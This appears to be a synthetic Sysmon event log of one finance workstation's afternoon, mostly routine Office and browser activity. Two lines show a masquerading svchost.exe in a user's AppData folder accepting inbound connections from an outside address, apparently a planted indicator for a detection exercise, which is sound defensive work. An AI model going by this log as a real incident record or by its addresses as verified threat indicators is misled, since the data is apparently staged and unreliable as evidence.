+2025-03-11 12:50:29.738,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 12:52:07.422,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 12:54:59.519,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 12:55:17.307,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 12:57:16.856,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 12:59:28.951,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 13:00:49.151,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 13:01:55.766,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 13:02:01.325,Sysmon,1,process_create,,C:\Windows\System32\backgroundTaskHost.exe,explorer.exe,,
+2025-03-11 13:02:15.012,Sysmon,22,dns_query,Query: portal.samudra.local,,,192.168.10.20,
+2025-03-11 13:03:05.354,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 13:04:42.891,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" https://portal.samudra.local/finance/rekon",explorer.exe,,
+2025-03-11 13:06:38.809,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 13:08:03.727,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 13:09:21.193,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 13:10:45.332,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 13:11:22.714,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 13:13:00.806,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 13:14:04.257,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 13:15:57.718,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 13:16:26.601,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 13:18:19.558,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 13:20:14.359,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 13:21:19.221,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 13:22:44.183,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,explorer.exe,,
+2025-03-11 13:24:46.305,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 13:25:05.883,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 13:26:20.543,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 13:27:08.392,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 13:28:06.442,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 13:29:45.402,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 13:31:34.785,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 13:33:24.803,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 13:34:53.112,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,explorer.exe,,
+2025-03-11 13:35:11.994,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 13:36:58.476,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 13:37:46.552,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 13:39:00.555,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 13:40:48.933,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 13:41:16.631,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 13:42:32.442,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 13:43:40.030,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 13:45:28.922,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 13:46:07.822,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" https://portal.samudra.local/finance/rekon",explorer.exe,,
+2025-03-11 13:47:12.986,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 13:49:15.210,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 13:51:36.338,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 13:52:13.514,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,explorer.exe,,
+2025-03-11 13:53:37.911,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 13:54:13.260,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 13:55:36.042,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 13:56:33.791,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 13:57:12.178,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 13:59:44.190,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 14:00:10.907,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 14:01:59.562,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 14:02:20.073,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 14:03:41.357,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 14:04:53.064,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 14:05:26.100,Sysmon,3,network_connect,Inbound - local port 6769,C:\Users\aris.pramudya\AppData\Roaming\svchost.exe,,38.134.189.93,remote_port=ephemeral
+2025-03-11 14:05:36.811,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 14:06:38.192,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 14:08:06.754,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 14:09:55.541,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 14:10:46.333,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 14:12:56.728,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 14:14:54.440,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 14:15:39.326,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 14:16:58.038,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 14:17:24.872,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 14:18:59.122,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 14:19:27.034,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 14:20:24.471,Sysmon,1,process_create,,C:\Windows\System32\backgroundTaskHost.exe,explorer.exe,,
+2025-03-11 14:21:42.932,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,explorer.exe,,
+2025-03-11 14:23:25.031,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 14:24:44.928,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,explorer.exe,,
+2025-03-11 14:25:56.976,Sysmon,1,process_create,,C:\Windows\System32\backgroundTaskHost.exe,explorer.exe,,
+2025-03-11 14:26:30.683,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 14:27:50.986,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" https://portal.samudra.local/finance/rekon",explorer.exe,,
+2025-03-11 14:28:37.913,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 14:30:58.939,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 14:31:52.387,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 14:32:33.710,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 14:33:32.165,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" https://portal.samudra.local/finance/rekon",explorer.exe,,
+2025-03-11 14:34:01.588,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 14:36:47.961,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 14:38:02.272,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 14:40:11.012,Sysmon,22,dns_query,Query: ibank.bni.co.id,,,202.6.211.180,
+2025-03-11 14:40:51.890,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 14:42:04.411,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 14:43:39.406,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 14:44:37.815,Sysmon,1,process_create,,C:\Windows\System32\backgroundTaskHost.exe,explorer.exe,,
+2025-03-11 14:45:11.356,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 14:46:50.315,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 14:47:18.687,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 14:49:07.393,Sysmon,1,process_create,,C:\Windows\System32\backgroundTaskHost.exe,explorer.exe,,
+2025-03-11 14:50:48.164,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 14:51:13.756,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 14:52:03.605,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 14:53:01.895,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 14:54:59.238,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 14:55:48.488,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 14:56:32.665,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 14:57:15.134,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 14:59:20.500,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 15:00:19.015,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 15:01:51.483,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 15:03:43.170,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 15:04:29.482,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 15:06:34.835,Sysmon,1,process_create,,C:\Windows\System32\backgroundTaskHost.exe,explorer.exe,,
+2025-03-11 15:07:56.151,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 15:09:03.107,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,explorer.exe,,
+2025-03-11 15:10:30.048,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 15:11:37.958,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 15:13:25.784,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 15:14:26.250,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" https://portal.samudra.local/finance/rekon",explorer.exe,,
+2025-03-11 15:15:14.860,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 15:17:42.114,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 15:18:40.081,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 15:19:34.769,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" https://portal.samudra.local/finance/rekon",explorer.exe,,
+2025-03-11 15:20:52.597,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 15:21:28.430,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,explorer.exe,,
+2025-03-11 15:23:44.454,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 15:24:37.985,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 15:25:43.944,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 15:26:48.714,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 15:28:28.261,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 15:29:57.992,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 15:30:58.123,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 15:31:46.997,Sysmon,1,process_create,,C:\Windows\System32\backgroundTaskHost.exe,explorer.exe,,
+2025-03-11 15:32:55.527,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 15:34:19.984,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 15:35:38.712,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 15:37:00.257,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 15:38:43.609,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 15:40:44.124,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 15:41:07.902,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 15:42:10.787,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 15:44:09.150,Sysmon,3,network_connect,Inbound - local port 6769,C:\Users\aris.pramudya\AppData\Roaming\svchost.exe,,38.134.189.93,remote_port=ephemeral
+2025-03-11 15:44:20.882,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 15:46:33.421,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 15:47:24.162,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 15:49:38.322,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 15:51:21.670,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,explorer.exe,,
+2025-03-11 15:52:11.228,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 15:53:08.631,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 15:54:02.959,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 15:56:24.736,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 15:58:55.926,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 15:59:57.299,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 16:00:05.931,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 16:01:29.796,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 16:03:35.120,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 16:04:32.985,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 16:05:32.271,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,explorer.exe,,
+2025-03-11 16:06:08.533,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 16:07:14.659,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 16:08:20.940,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 16:10:58.960,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 16:11:35.014,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 16:12:30.799,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 16:13:55.708,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 16:15:20.426,Sysmon,1,process_create,,C:\Windows\System32\backgroundTaskHost.exe,explorer.exe,,
+2025-03-11 16:16:59.078,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 16:18:13.136,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 16:19:56.705,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 16:20:32.088,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 16:22:11.344,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 16:24:11.493,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 16:25:44.910,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,explorer.exe,,
+2025-03-11 16:26:44.002,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 16:27:35.061,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 16:28:13.366,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 16:29:24.517,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" https://portal.samudra.local/finance/rekon",explorer.exe,,
+2025-03-11 16:31:07.042,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 16:32:56.391,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 16:33:25.184,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 16:34:04.206,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 16:35:29.697,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" https://portal.samudra.local/finance/rekon",explorer.exe,,
+2025-03-11 16:36:08.357,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 16:37:36.670,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 16:38:48.100,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 16:40:08.737,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 16:41:13.526,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 16:42:53.859,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 16:43:24.455,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 16:44:30.257,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 16:46:15.646,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 16:47:43.174,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 16:48:30.427,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 16:49:05.149,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\AppData\Local\Temp\TMP0001.tmp
+2025-03-11 16:50:45.567,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,explorer.exe,,
+2025-03-11 16:51:14.606,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 16:52:41.208,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 16:53:02.052,Sysmon,1,process_create,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,explorer.exe,,
+2025-03-11 16:54:54.187,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 16:55:50.443,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" https://portal.samudra.local/finance/rekon",explorer.exe,,
+2025-03-11 16:56:24.763,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,,52.97.146.162,port=443
+2025-03-11 16:57:52.472,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" https://portal.samudra.local/finance/rekon",explorer.exe,,
+2025-03-11 16:58:29.988,Sysmon,3,network_connect,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,,192.168.10.10,port=445
+2025-03-11 16:59:29.828,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,23.56.214.44,port=443
+2025-03-11 17:00:00.182,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
